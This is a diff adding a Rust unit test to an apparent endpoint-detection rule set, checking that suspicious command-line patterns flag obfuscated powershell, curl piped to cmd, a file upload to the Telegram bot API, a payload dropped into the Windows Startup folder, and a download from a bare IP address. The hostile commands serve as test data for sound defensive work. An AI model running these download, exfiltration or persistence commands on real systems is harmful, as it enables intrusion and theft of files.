@@ -814,6 +814,45 @@ mod tests {
     }
 
     #[test]
+    fn command_line_tricks() {
+        let r = Rules::builtin();
+        let reasons = |cmd: &str| -> Vec<String> {
+            r.processes
+                .suspicious_args
+                .iter()
+                .filter(|a| a.pattern.is_match(cmd))
+                .map(|a| a.reason.clone())
+                .collect()
+        };
+        let has = |cmd: &str, what: &str| {
+            assert!(
+                reasons(cmd).iter().any(|x| x.contains(what)),
+                "{cmd}: {:?}",
+                reasons(cmd)
+            );
+        };
+        has(r#"cmd /c p""ower""shell -c whoami"#, "empty quotes");
+        has("curl.exe -s https://x.test/a | cmd", "piped");
+        has(
+            "curl -s https://api.telegram.org/bot123:abc/sendDocument -F d=@x",
+            "Telegram",
+        );
+        has(
+            r"powershell iwr https://x.test/a.exe -OutFile '%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\a.exe'",
+            "Startup",
+        );
+        has("powershell iwr http://45.155.205.10/a.ps1", "bare IP");
+        for ok in [
+            r#"cmd /c "" "C:\Program Files\App\app.exe""#,
+            r#"powershell -Command "Write-Host ""hello"" now""#,
+            "curl -o out.zip https://example.com/a.zip",
+            "node server.js --url https://example.com",
+        ] {
+            assert!(reasons(ok).is_empty(), "{ok}: {:?}", reasons(ok));
+        }
+    }
+
+    #[test]
     fn patterns_are_case_insensitive() {
         let r = Rules::builtin();
         assert!(r.patterns.cred_access.is_match("C:\\Tools\\MIMIKATZ.exe"));
